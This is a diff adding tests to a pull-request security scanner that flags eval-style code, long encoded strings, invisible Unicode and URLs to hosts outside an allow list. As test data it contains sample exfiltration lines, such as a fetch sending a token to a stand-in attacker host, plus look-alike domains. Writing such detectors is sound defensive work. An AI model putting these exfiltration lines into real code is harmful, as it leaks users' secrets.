@@ -159,7 +159,7 @@ describe('scanAddedLines', () => {
 
   it('does not report a removed or context line — paired with the added case above', () => {
     const r = scanAddedLines(diff('src/c.ts', 'plain'))
-    expect(r).toEqual({ bidi: [], zeroWidth: [], binary: [] })
+    expect(r).toEqual({ bidi: [], zeroWidth: [], binary: [], evalish: [], encoded: [], hosts: [] })
   })
 
   it('reads an added line whose content starts with "++ " as content, not as a file header', () => {
@@ -232,6 +232,44 @@ describe('scanAddedLines', () => {
     expect(scanAddedLines(diff('src/g.ts', 'a\u200Fb')).zeroWidth).toEqual([{ file: 'src/g.ts', line: 11 }])
   })
 
+  it('flags code evaluation in source, and not the same words in prose', () => {
+    for (const l of ['const f = eval(src)', 'return new Function("a", body)', 'vm.runInNewContext(code)']) {
+      expect(scanAddedLines(diff('src/x.ts', l)).evalish, l).toEqual([{ file: 'src/x.ts', line: 11 }])
+    }
+    expect(scanAddedLines(diff('docs/x.md', 'never call eval(input)')).evalish).toEqual([])
+    expect(scanAddedLines(diff('src/x.ts', 'const evaluate = (x) => x')).evalish).toEqual([])
+  })
+
+  it('flags a long encoded string in any file, and not an integrity hash or a SHA-256', () => {
+    expect(scanAddedLines(diff('src/p.ts', `const p = "${'QUJD'.repeat(26)}"`)).encoded).toEqual([{ file: 'src/p.ts', line: 11 }])
+    expect(scanAddedLines(diff('data/p.json', `"${'ab12'.repeat(21)}"`)).encoded).toHaveLength(1)
+    const integrity = 'integrity: sha512-pKvURIxJVi2CgRXROh/M6pJ/UrTVRZKX+LQ+QtqJI4vBNibkPcs43bCCSIkn7JBPtCBXRDmD6IWFF51QVRr+Yg=='
+    const sha256 = 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855'
+    expect(scanAddedLines(diff('pnpm-lock.yaml', integrity, sha256)).encoded).toEqual([])
+  })
+
+  it('flags a URL to a host outside allowedHosts, in source only, with the host named', () => {
+    const r = scanAddedLines(diff('src/h.ts', 'fetch("https://collect.attacker.io/x?d=" + token)', 'new WebSocket(`wss://Relay.Evil.net:443`)'), CONFIG)
+    expect(r.hosts).toEqual([
+      { file: 'src/h.ts', line: 11, host: 'collect.attacker.io' },
+      { file: 'src/h.ts', line: 12, host: 'relay.evil.net' },
+    ])
+    expect(scanAddedLines(diff('docs/h.md', 'see https://collect.attacker.io'), CONFIG).hosts).toEqual([])
+  })
+
+  it('lets listed hosts through, and only them: a wildcard covers subdomains, not look-alikes', () => {
+    const ok = ['http://localhost:4000', 'http://127.0.0.1', 'http://192.168.0.9:4000', 'https://relay.example.com', 'https://www.tapflow.dev/x', 'https://github.com/a/b', 'http://x.invalid']
+    expect(scanAddedLines(diff('src/ok.ts', ...ok), CONFIG).hosts).toEqual([])
+    const bad = ['https://example.com.attacker.io', 'https://tapflow.dev.evil.io', 'https://notexample.com', 'https://raw.githubusercontent.com/x', 'http://192.169.0.1']
+    expect(scanAddedLines(diff('src/bad.ts', ...bad), CONFIG).hosts.map((h) => h.host)).toEqual([
+      'example.com.attacker.io', 'tapflow.dev.evil.io', 'notexample.com', 'raw.githubusercontent.com', '192.169.0.1',
+    ])
+  })
+
+  it('with no allow list, every host is unlisted — the list is what quiets them', () => {
+    expect(scanAddedLines(diff('src/h.ts', 'http://localhost')).hosts).toEqual([{ file: 'src/h.ts', line: 11, host: 'localhost' }])
+  })
+
   it('reads CRLF diffs', () => {
     const r = scanAddedLines(diff('src/d.ts', 'x\u202Ey').replaceAll('\n', '\r\n'))
     expect(r.bidi).toEqual([{ file: 'src/d.ts', line: 11 }])
@@ -276,6 +314,12 @@ describe('decide', () => {
 
   it('an invisible character is flagged, never a quiet success', () => {
     expect(decide({ ...base, unicode: { bidi: [], zeroWidth: [{ file: 'a', line: 1 }], binary: [] } })).toEqual({ state: 'success', description: 'review: invisible characters · cfg:abc1234', label: true })
+  })
+
+  it('code signals flag the PR without failing it, and count hosts once each', () => {
+    const at = (n) => Array.from({ length: n }, (_, i) => ({ file: 'a', line: i }))
+    const d = decide({ ...base, unicode: { ...base.unicode, evalish: at(1), encoded: at(2), hosts: [{ file: 'a', line: 1, host: 'x.io' }, { file: 'b', line: 2, host: 'x.io' }, { file: 'b', line: 3, host: 'y.io' }] } })
+    expect(d).toEqual({ state: 'success', description: 'review: code evaluation, long encoded string, 2 unlisted host(s) · cfg:abc1234', label: true })
   })
 
   it('keeps every description within the status API limit of 140 characters', () => {
@@ -443,6 +487,15 @@ describe('run', () => {
     const w = f.writes()
     expect(w).toHaveLength(1)
     expect(w[0].some((x) => x.includes('/issues/21/labels'))).toBe(true)
+  })
+
+  it('passes the allow list to the scan and names each unlisted host in the summary', () => {
+    const d = ['diff --git a/src/a.ts b/src/a.ts', '--- a/src/a.ts', '+++ b/src/a.ts', '@@ -0,0 +1,2 @@', '+fetch("https://drop.attacker.io/</code>")', '+fetch("http://localhost:4000")', ''].join('\n')
+    const f = fakeGh({ prs: [fork(22, 'ppp')], files: { 22: [{ filename: 'src/a.ts' }] }, diffs: { 22: d } })
+    const report = run(opts(f.gh))
+    expect(field(statusWrite(f.writes()), 'description')).toBe('review: 1 unlisted host(s) · cfg:abc1234')
+    expect(report).toContain('unlisted host <code>drop.attacker.io</code>')
+    expect(report).not.toContain('localhost')
   })
 
   it('returns a summary whose PR-derived text cannot break out of its markup', () => {
